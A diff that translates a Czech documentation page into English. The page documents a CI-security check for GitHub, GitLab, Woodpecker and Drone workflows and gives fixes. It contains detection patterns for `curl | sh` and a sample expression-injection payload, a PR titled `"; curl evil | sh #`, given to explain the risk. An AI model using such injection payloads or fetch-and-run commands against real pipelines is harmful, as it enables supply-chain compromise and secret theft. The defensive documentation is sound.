@@ -1,73 +1,73 @@
-# ci-security – Rizikové nastavení CI workflow
+# ci-security – Risky CI workflow settings
 
-**Kategorie:** Bezpečnost · **Severity:** MEDIUM (některé nálezy HIGH) · **Automatická oprava:** jen připnutí akcí
+**Category:** Security · **Severity:** MEDIUM (some findings HIGH) · **Automatic fix:** pinning actions only
 
-## Co kontrola hledá
+## What the check looks for
 
-Projde `.github/workflows/*.yml`, `.forgejo/workflows/*.yml`, `.gitea/workflows/*.yml`, `.gitlab-ci.yml`, `.woodpecker.yml` / `.woodpecker/` a `.drone.yml` (jen čte přes `yaml.safe_load`, nic z nich nespouští ani nestahuje).
+Reads `.github/workflows/*.yml`, `.forgejo/workflows/*.yml`, `.gitea/workflows/*.yml`, `.gitlab-ci.yml`, `.woodpecker.yml` / `.woodpecker/` and `.drone.yml` (read only via `yaml.safe_load`, nothing is executed or downloaded).
 
-Jsi-li na jiné větvi než výchozí, projde i workflow GitHub Actions, Forgejo a Gitea z výchozí větve (přednostně z remote, např. `origin/main`), která se od pracovního stromu liší: události `pull_request_target`, `workflow_run`, `issue_comment` a `schedule` spouštějí workflow v podobě z výchozí větve, takže riziko tam platí, i když ho tvoje větev už opravila. Takový nález začíná „na výchozí větvi main:“ a automatická oprava se k němu nenabízí. Soubory se čtou z gitu (`git ls-tree`, `git cat-file`), nic se nepřepíná.
+If you are on a branch other than the default one, it also reads the GitHub Actions, Forgejo and Gitea workflows from the default branch (preferably from the remote, e.g. `origin/main`) that differ from the working tree: the `pull_request_target`, `workflow_run`, `issue_comment` and `schedule` events run the workflow as it is on the default branch, so the risk applies there even if your branch has already fixed it. Such a finding starts with “on the default branch main:” and no automatic fix is offered for it. Files are read from git (`git ls-tree`, `git cat-file`), nothing is checked out.
 
-GitHub Actions, Forgejo a Gitea:
+GitHub Actions, Forgejo and Gitea:
 
-- **Akce nepřipnutá na commit SHA** – `uses: owner/action@v4` místo `@<40 hex>`. Závažnost podle vlastníka akce a podle toho, na co ref ukazuje:
+- **Action not pinned to a commit SHA** – `uses: owner/action@v4` instead of `@<40 hex>`. Severity depends on who owns the action and what the ref points to:
 
-  | | tag verze (`@v4`, `@v1.2.3`, `@v2.0.0-rc.1`, zkrácené SHA) | větev (`@master`, `@main`, `@stable`, cokoli, co není verze) |
+  | | version tag (`@v4`, `@v1.2.3`, `@v2.0.0-rc.1`, short SHA) | branch (`@master`, `@main`, `@stable`, anything that is not a version) |
   |---|---|---|
   | GitHub (`actions/…`, `github/…`) | low | medium |
-  | třetí strana | medium; **high** ve workflow, které pracuje s tajemstvími | medium; **high** ve workflow, které pracuje s tajemstvími |
+  | third party | medium; **high** in a workflow that uses secrets | medium; **high** in a workflow that uses secrets |
 
-  Větev se mění s každým pushem do repa akce, bez vydání a bez toho, aby šlo zpětně zjistit, jaký kód běžel – proto je vážnější než tag. High je ale vyhrazené pro případ, kdy cizí kód dostane tajemství (nebo `secrets: inherit` u volaného workflow); větev třetí strany bez tajemství (např. doporučené `dtolnay/rust-toolchain@master`) je medium jako tag. Vážnost větve ukazuje zpráva („master je větev, ne verze“), pořadí (větve jsou mezi nepřipnutými akcemi workflow první) a data nálezu: `owner` (`first-party` / `third-party`) a `ref_type` (`version` / `branch`). Klíč nálezu se se závažností nemění, výjimky v allowlistu dál platí. Lokální akce (`./…`) a vlastníci z `[ci] trusted_action_owners` se nehlásí.
-- **Volaný (reusable) workflow nepřipnutý na SHA** – `jobs.<id>.uses: owner/repo/.github/workflows/x.yml@v1`. Stejná pravidla jako u akcí; **high**, pokud mu job předává tajemství (`secrets: inherit`).
-- **`pull_request_target` s checkoutem kódu z PR** (`ref: ${{ github.event.pull_request.head.sha }}`) – high. Totéž u `issue_comment`: tam se hlava PR zjišťuje v jiném kroku, takže stačí checkout s jakýmkoli výrazem v `ref:` (`${{ steps.pr.outputs.head_sha }}`), `refs/pull/…` nebo `gh pr checkout`.
-- **Injekce výrazu do `run:`** z polí, která ovládá autor PR nebo issue (`github.event.issue.title`, `…pull_request.title`, `github.head_ref`, `…comment.body` …) – high.
-- **Široká oprávnění tokenu** – `permissions: write-all`, nebo chybějící `permissions` u workflow spouštěného cizími PR (`pull_request_target`, `workflow_run`, `issue_comment`) – medium.
-- **Tajemství vypisovaná do logu** – `echo ${{ secrets.X }}`, nebo `set -x` v kroku, který pracuje s tajemstvím – medium.
-- **`secrets: inherit` u volaného workflow z cizího repa** – volaný workflow dostane všechna tajemství repa – medium. Lokální `./.github/workflows/…` se nehlásí.
-- **`curl … | sh` v kroku `run:`** – stažený skript se spustí bez kontroly – medium. Počítají se i podoby `sh -c "$(curl …)"`, `bash <(curl …)`, `curl … | python3 -` (Python jen se skriptem ze vstupu, ne `| python3 -c '…'` ani `| python3 -m json.tool`) a příkaz rozdělený na víc řádků zpětným lomítkem. Text v uvozovkách za `echo`/`printf` (`echo "curl … | sh je špatně"`) se nehodnotí; substituce příkazu v dvojitých uvozovkách (`echo "$(curl … | sh)"`, `` echo "`…`" ``) shell spustí, ta se hodnotí.
-- **Nedůvěryhodný vstup v `GITHUB_ENV`, `GITHUB_PATH` nebo `GITHUB_OUTPUT`** – krok zapisuje proměnnou, jejíž hodnotu ovládá autor PR nebo issue (`env: BRANCH: ${{ github.head_ref }}` → `echo "B=$BRANCH" >> $GITHUB_ENV`). Proměnná může být z `env:` kroku, jobu i celého workflow; zápis přes `>>`, `| tee -a "$GITHUB_ENV"`, blokem `{ …; } >> "$GITHUB_ENV"` i přes heredoc (`cat >> "$GITHUB_ENV" <<EOF`). High u `GITHUB_ENV`/`GITHUB_PATH` ve workflow spouštěném cizím obsahem (`pull_request_target`, `workflow_run`, `issue_comment` …), jinak medium.
-- **Checkout bez `persist-credentials: false`** ve workflow, které běží nad cizím kódem (`pull_request_target`, `workflow_run`, `issue_comment` – medium) nebo v jobu, který nahrává artefakty (`upload-artifact` – low). Token zůstane v `.git/config` a může odejít s artefaktem.
-- **Image bez digestu** v `container:`, `services:` a `uses: docker://…` – low s tagem, medium bez tagu nebo s `:latest`. Image zadaný výrazem `${{ }}` se nehodnotí.
-- **`workflow_run` stahuje artefakty bez ověření původu** (`actions/download-artifact`, `gh run download` …) a nikde nekontroluje `github.event.workflow_run.head_repository` – medium.
-- **`dependabot.yml` bez ekosystému `github-actions`** – Dependabot je nastavený, ale akce ve workflow neaktualizuje – low. Bez Dependabotu hlásí `dependency-bot-missing`.
-- **`self-hosted` runner ve veřejném repu** (GitHub) – high.
+  A branch changes with every push to the action's repo, with no release and no way to tell afterwards which code ran – so it is more serious than a tag. High is reserved for foreign code that gets secrets (or `secrets: inherit` for a called workflow); a third-party branch without secrets (e.g. the recommended `dtolnay/rust-toolchain@master`) is medium like a tag. The branch is marked by the message ("master is a branch, not a version"), by the order (branches come first among a workflow's unpinned actions) and by the finding data: `owner` (`first-party` / `third-party`) and `ref_type` (`version` / `branch`). The finding key does not change with the severity, so allowlist entries keep matching. Local actions (`./…`) and owners listed in `[ci] trusted_action_owners` are not reported.
+- **Called (reusable) workflow not pinned to a SHA** – `jobs.<id>.uses: owner/repo/.github/workflows/x.yml@v1`. Same rules as actions; **high** when the job passes secrets to it (`secrets: inherit`).
+- **`pull_request_target` checking out PR code** (`ref: ${{ github.event.pull_request.head.sha }}`) – high. The same for `issue_comment`: there the PR head is looked up in another step, so a checkout with any expression in `ref:` (`${{ steps.pr.outputs.head_sha }}`), `refs/pull/…` or `gh pr checkout` is enough.
+- **Expression injection into `run:`** from fields controlled by the PR or issue author (`github.event.issue.title`, `…pull_request.title`, `github.head_ref`, `…comment.body` …) – high.
+- **Broad token permissions** – `permissions: write-all`, or missing `permissions` in a workflow triggered by foreign PRs (`pull_request_target`, `workflow_run`, `issue_comment`) – medium.
+- **Secrets printed to the log** – `echo ${{ secrets.X }}`, or `set -x` in a step that uses a secret – medium.
+- **`secrets: inherit` for a called workflow from another repo** – the called workflow gets every secret of the repo – medium. Local `./.github/workflows/…` is not reported.
+- **`curl … | sh` in a `run:` step** – the downloaded script runs unchecked – medium. The forms `sh -c "$(curl …)"`, `bash <(curl …)`, `curl … | python3 -` (Python only with the script from stdin, not `| python3 -c '…'` or `| python3 -m json.tool`) and a command split over several lines with a backslash count too. Quoted text after `echo`/`printf` (`echo "curl … | sh is bad"`) is not assessed; a command substitution in double quotes (`echo "$(curl … | sh)"`, `` echo "`…`" ``) is run by the shell and is assessed.
+- **Untrusted input in `GITHUB_ENV`, `GITHUB_PATH` or `GITHUB_OUTPUT`** – the step writes a variable whose value is controlled by the PR or issue author (`env: BRANCH: ${{ github.head_ref }}` → `echo "B=$BRANCH" >> $GITHUB_ENV`). The variable may come from the `env:` of the step, the job or the whole workflow; writes through `>>`, `| tee -a "$GITHUB_ENV"`, a block `{ …; } >> "$GITHUB_ENV"` and a heredoc (`cat >> "$GITHUB_ENV" <<EOF`) all count. High for `GITHUB_ENV`/`GITHUB_PATH` in a workflow triggered by foreign content (`pull_request_target`, `workflow_run`, `issue_comment` …), medium otherwise.
+- **Checkout without `persist-credentials: false`** in a workflow that runs on foreign code (`pull_request_target`, `workflow_run`, `issue_comment` – medium) or in a job that uploads artifacts (`upload-artifact` – low). The token stays in `.git/config` and can leave with the artifact.
+- **Image without a digest** in `container:`, `services:` and `uses: docker://…` – low with a tag, medium without a tag or with `:latest`. An image given by a `${{ }}` expression is not assessed.
+- **`workflow_run` downloads artifacts without checking their origin** (`actions/download-artifact`, `gh run download` …) and never checks `github.event.workflow_run.head_repository` – medium.
+- **`dependabot.yml` without the `github-actions` ecosystem** – Dependabot is set up but does not update the actions in workflows – low. Without Dependabot, `dependency-bot-missing` reports it.
+- **`self-hosted` runner in a public repo** (GitHub) – high.
 
-**GitLab CI** (`.gitlab-ci.yml` a soubory z lokálních `include:`, i se zástupnými znaky):
+**GitLab CI** (`.gitlab-ci.yml` and files from local `include:`, wildcards included):
 
-- **Image bez pevného tagu** (`image:`, `services:` globálně, v `default:` i v jobech) – medium bez tagu nebo s `:latest`, low s tagem bez digestu. Image s proměnnou (`$IMAGE`) se nehodnotí.
-- **Nepřipnutý `include:`** – `project:` bez `ref:` (medium) nebo s `ref:` na větev či tag (low), `remote:` / URL (medium), `component:` bez verze nebo s `@~latest` (medium). `local:` a `template:` (šablony GitLabu) se nehlásí.
-- **Tajemství vypisovaná do logu** – `echo $DEPLOY_TOKEN` u proměnné, jejíž název vypadá jako tajemství (`TOKEN`, `SECRET`, `PASSWORD`, `API_KEY` …); `| docker login --password-stdin` ani `> soubor` se nepočítá – medium.
-- **`curl … | sh`** ve `script:`, `before_script:` a `after_script:` (stejné podoby jako u GitHubu) – medium. Značka `!reference [.job, script]` se čte jako odkaz a nebrání kontrole zbytku souboru.
-- **Proměnné ovládané autorem MR nebo commitu** (`CI_MERGE_REQUEST_TITLE`, `CI_MERGE_REQUEST_DESCRIPTION`, `CI_COMMIT_MESSAGE`, `CI_COMMIT_TITLE`, `CI_COMMIT_REF_NAME` …) vložené do skriptu bez uvozovek – medium; v `eval` nebo `sh -c` i s uvozovkami – high. Uvnitř testu `[[ … ]]` bashe (`if [[ $CI_COMMIT_BRANCH == "main" ]]`) se proměnná nedělí na slova ani nerozbaluje, uvozovky tam nejsou potřeba a nehlásí se – jen když test stojí na místě příkazu a neobsahuje aritmetiku (`-eq`, `-lt`…, `$((…))`), `-v`/`-R`, substituci příkazu (`$(…)`, `` `…` ``) ani rozšířené `${…}`. Jednoduchá závorka `[ $VAR = x ]`, `echo [[ $VAR ]]` nebo proměnná za testem (`[[ … ]] && eval $VAR`) se hlásí dál. Substituce příkazu v dvojitých uvozovkách začíná novou příkazovou řádku: `"$(git log $CI_COMMIT_BRANCH)"` proměnnou rozdělí na slova a hlásí se, `"$(git log "$CI_COMMIT_BRANCH")"` ne (stejně u `` "`…`" ``). Nepřímé `${!CI_COMMIT_BRANCH}` vezme obsah proměnné jako název jiné proměnné a index pole (`a[$(příkaz)]`) vyhodnotí jako kód – hlásí se i v uvozovkách jako high.
+- **Image without a fixed tag** (`image:`, `services:` globally, in `default:` and in jobs) – medium without a tag or with `:latest`, low with a tag but no digest. Images with a variable (`$IMAGE`) are not assessed.
+- **Unpinned `include:`** – `project:` without `ref:` (medium) or with `ref:` pointing to a branch or tag (low), `remote:` / URL (medium), `component:` without a version or with `@~latest` (medium). `local:` and `template:` (GitLab templates) are not reported.
+- **Secrets printed to the log** – `echo $DEPLOY_TOKEN` for a variable whose name looks like a secret (`TOKEN`, `SECRET`, `PASSWORD`, `API_KEY` …); `| docker login --password-stdin` and `> file` do not count – medium.
+- **`curl … | sh`** in `script:`, `before_script:` and `after_script:` (the same forms as for GitHub) – medium. The `!reference [.job, script]` tag is read as a reference and does not stop the rest of the file from being checked.
+- **Variables controlled by the MR or commit author** (`CI_MERGE_REQUEST_TITLE`, `CI_MERGE_REQUEST_DESCRIPTION`, `CI_COMMIT_MESSAGE`, `CI_COMMIT_TITLE`, `CI_COMMIT_REF_NAME` …) inserted into a script without quotes – medium; in `eval` or `sh -c` even when quoted – high. Inside a bash `[[ … ]]` test (`if [[ $CI_COMMIT_BRANCH == "main" ]]`) the variable is not split into words or expanded, so quotes are not needed there and it is not reported – only when the test is in command position and contains no arithmetic (`-eq`, `-lt`…, `$((…))`), `-v`/`-R`, command substitution (`$(…)`, `` `…` ``) or extended `${…}`. A single bracket `[ $VAR = x ]`, `echo [[ $VAR ]]` or a variable after the test (`[[ … ]] && eval $VAR`) is still reported. A command substitution in double quotes starts a new command line: `"$(git log $CI_COMMIT_BRANCH)"` splits the variable into words and is reported, `"$(git log "$CI_COMMIT_BRANCH")"` is not (the same for `` "`…`" ``). Indirect `${!CI_COMMIT_BRANCH}` takes the variable's content as the name of another variable and evaluates an array index (`a[$(command)]`) as code – it is reported even in quotes, as high.
 
-**Woodpecker** (`.woodpecker.yml`, `.woodpecker/*.yml`) a **Drone** (`.drone.yml`, i více pipeline v jednom souboru):
+**Woodpecker** (`.woodpecker.yml`, `.woodpecker/*.yml`) and **Drone** (`.drone.yml`, also several pipelines in one file):
 
-- **Nepřipnuté image a pluginy** v krocích a službách – medium bez tagu nebo s `:latest`, low s tagem; plugin, který dostává tajemství (`from_secret`), je medium i s tagem.
-- **`privileged: true`** – kontejner má plný přístup k runneru – high.
-- **`curl … | sh`** v `commands:` – medium.
+- **Unpinned images and plugins** in steps and services – medium without a tag or with `:latest`, low with a tag; a plugin that receives secrets (`from_secret`) is medium even with a tag.
+- **`privileged: true`** – the container has full access to the runner – high.
+- **`curl … | sh`** in `commands:` – medium.
 
-**Známé zranitelné nebo kompromitované verze akcí** (např. `tj-actions/changed-files@v45`) hlásí `deps-vulnerable` podle OSV.dev (ekosystém GitHub Actions) – je potřeba síť.
+**Known vulnerable or compromised action versions** (e.g. `tj-actions/changed-files@v45`) are reported by `deps-vulnerable` from OSV.dev (GitHub Actions ecosystem) – this needs the network.
 
-Workflow a konfigurace GitLab CI, Woodpecker a Drone, které nejsou platný YAML, se ohlásí jako `scan-incomplete` se seznamem souborů – kontrola jejich obsah neviděla.
+Workflows and GitLab CI, Woodpecker and Drone configurations that are not valid YAML are reported as `scan-incomplete` with the list of files – the check did not see their content.
 
-## Proč to vadí
+## Why it matters
 
-Tag akce (`@v4`) může autor akce – nebo útočník, který převezme jeho účet – kdykoli přesunout na jiný kód, a ten pak běží s přístupem k tvým tajemstvím (případ `tj-actions/changed-files`, 2025). `pull_request_target` běží s právy repa, takže checkout kódu z cizího PR mu tato práva předá. Výraz `${{ … }}` v `run:` se vloží do shellu dřív, než se spustí – název PR `"; curl evil | sh #` se tak vykoná. Self-hosted runner ve veřejném repu nechá cizí PR spustit kód na tvém stroji.
+An action tag (`@v4`) can be moved to different code at any time by the action's author – or by an attacker who takes over their account – and that code then runs with access to your secrets (the `tj-actions/changed-files` case, 2025). `pull_request_target` runs with the repo's permissions, so checking out code from a foreign PR hands those permissions over. A `${{ … }}` expression in `run:` is substituted into the shell before it runs – a PR titled `"; curl evil | sh #` gets executed. A self-hosted runner in a public repo lets a foreign PR run code on your machine.
 
-## Co udělá léčba
+## What the treatment does
 
-1. V opravné větvi připne akce v `uses:` na commit SHA zjištěné přes API GitHubu; původní tag nechá v komentáři (`# v4`).
-2. Akci, jejíž SHA zjistit nejde (bez sítě, neznámý tag), nechá beze změny a řekne to v náhledu.
+1. In the fix branch it pins the actions in `uses:` to a commit SHA found through the GitHub API; the original tag stays in a comment (`# v4`).
+2. An action whose SHA cannot be found (no network, unknown tag) is left as it is and the preview says so.
 
-## Co zbývá na tobě
+## What is left to you
 
-1. Ostatní pravidla (oprávnění tokenu, injekce výrazů do `run:`, `pull_request_target`…) oprav podle postupu níže.
+1. Fix the other rules (token permissions, expression injection into `run:`, `pull_request_target`…) by the steps below.
 
-## Postup
+## Steps
 
-1. **Připni akce na SHA** s tagem v komentáři: `uses: actions/checkout@08eba0b27e820071cde6df949e0beb9ba4906955 # v4`. Léčba to udělá sama, pokud SHA zjistí přes API GitHubu (náhled diffu, commit do větve oprav). Aktualizace pak hlídá Dependabot / Renovate.
-2. **`pull_request_target`:** nedělej checkout kódu z PR; pokud ho potřebuješ, použij `pull_request` (bez tajemství) a výsledek předej přes artefakt.
-3. **Injekce:** předej hodnotu přes proměnnou prostředí a v shellu ji uvozovej:
+1. **Pin actions to a SHA** with the tag in a comment: `uses: actions/checkout@08eba0b27e820071cde6df949e0beb9ba4906955 # v4`. The fix does this for you when it can resolve the SHA through the GitHub API (diff preview, commit to the fixes branch). Dependabot / Renovate then keep it up to date.
+2. **`pull_request_target`:** do not check out PR code; if you need it, use `pull_request` (without secrets) and pass the result on as an artifact.
+3. **Injection:** pass the value through an environment variable and quote it in the shell:
 
    ```yaml
    - env:
@@ -75,15 +75,15 @@ Tag akce (`@v4`) může autor akce – nebo útočník, který převezme jeho ú
      run: echo "$TITLE"
    ```
 
-4. **Oprávnění:** na začátek workflow `permissions: contents: read` a jobům přidávej jen to, co potřebují.
-5. **Tajemství v logu:** nevypisuj je (`echo`), `set -x` vypni před prací s tajemstvím (`set +x`).
-6. **Volané workflow:** připni je na SHA stejně jako akce a místo `secrets: inherit` předej jen tajemství, která volaný workflow potřebuje (`secrets: { TOKEN: ${{ secrets.TOKEN }} }`).
-7. **`curl | sh`:** stáhni skript do souboru, ověř kontrolní součet (`sha256sum -c`) a teprve pak spusť – nebo použij připnutou akci.
-8. **`GITHUB_ENV` / `GITHUB_PATH`:** nezapisuj do nich hodnoty od autora PR. Potřebuješ-li je, ověř je (`[[ "$BRANCH" =~ ^[A-Za-z0-9._/-]+$ ]]`) a do `GITHUB_OUTPUT` zapisuj jen ověřené hodnoty.
-9. **`persist-credentials: false`** přidej do `with:` u `actions/checkout`, kdykoli job nahrává artefakty nebo běží nad cizím kódem.
-10. **Image:** připni na digest, např. `image: postgres:16@sha256:…` (digest zjistíš přes `docker buildx imagetools inspect postgres:16`).
-11. **`workflow_run`:** zpracovávej artefakty jen z vlastního repa (`if: github.event.workflow_run.head_repository.full_name == github.repository`) a jejich obsah ber jako nedůvěryhodný vstup.
-12. **Dependabot:** do `.github/dependabot.yml` přidej `- package-ecosystem: github-actions` s `directory: /`.
-13. **GitLab:** image připni na digest (`image: python:3.12@sha256:…`), `include: project:` na commit (`ref: <sha>`), komponentu na verzi (`@1.2.3`) a `remote:` nahraď vlastní kopií v repu (`local:`). Proměnné od autora MR dávej do dvojitých uvozovek (`git commit -m "$CI_COMMIT_TITLE"`) a nikdy do `eval`. Tajemství označ v nastavení CI/CD jako *Masked* a nevypisuj je.
-14. **Woodpecker / Drone:** image a pluginy připni na digest, `privileged: true` nech jen u důvěryhodných pipeline (u Woodpeckeru jen pro pluginy z `WOODPECKER_PLUGINS_PRIVILEGED`) a nespouštěj je u cizích PR.
-15. **Self-hosted runner:** ve veřejném repu ho nepoužívej, nebo vyžaduj schválení běhů z forků (Settings → Actions → *Require approval for all outside collaborators*).
+4. **Permissions:** put `permissions: contents: read` at the top of the workflow and grant jobs only what they need.
+5. **Secrets in the log:** do not print them (`echo`); turn `set -x` off before working with secrets (`set +x`).
+6. **Called workflows:** pin them to a SHA like actions, and instead of `secrets: inherit` pass only the secrets the called workflow needs (`secrets: { TOKEN: ${{ secrets.TOKEN }} }`).
+7. **`curl | sh`:** download the script to a file, verify its checksum (`sha256sum -c`) and only then run it – or use a pinned action.
+8. **`GITHUB_ENV` / `GITHUB_PATH`:** do not write values from the PR author into them. If you need them, validate them (`[[ "$BRANCH" =~ ^[A-Za-z0-9._/-]+$ ]]`) and write only validated values to `GITHUB_OUTPUT`.
+9. **Add `persist-credentials: false`** to `with:` of `actions/checkout` whenever the job uploads artifacts or runs on foreign code.
+10. **Images:** pin them to a digest, e.g. `image: postgres:16@sha256:…` (get the digest with `docker buildx imagetools inspect postgres:16`).
+11. **`workflow_run`:** only process artifacts from your own repo (`if: github.event.workflow_run.head_repository.full_name == github.repository`) and treat their content as untrusted input.
+12. **Dependabot:** add `- package-ecosystem: github-actions` with `directory: /` to `.github/dependabot.yml`.
+13. **GitLab:** pin images to a digest (`image: python:3.12@sha256:…`), `include: project:` to a commit (`ref: <sha>`), components to a version (`@1.2.3`), and replace `remote:` with your own copy in the repo (`local:`). Put variables from the MR author in double quotes (`git commit -m "$CI_COMMIT_TITLE"`) and never into `eval`. Mark secrets as *Masked* in the CI/CD settings and do not print them.
+14. **Woodpecker / Drone:** pin images and plugins to a digest, keep `privileged: true` only for trusted pipelines (in Woodpecker only for plugins listed in `WOODPECKER_PLUGINS_PRIVILEGED`) and do not run them for foreign PRs.
+15. **Self-hosted runner:** do not use it in a public repo, or require approval for runs from forks (Settings → Actions → *Require approval for all outside collaborators*).
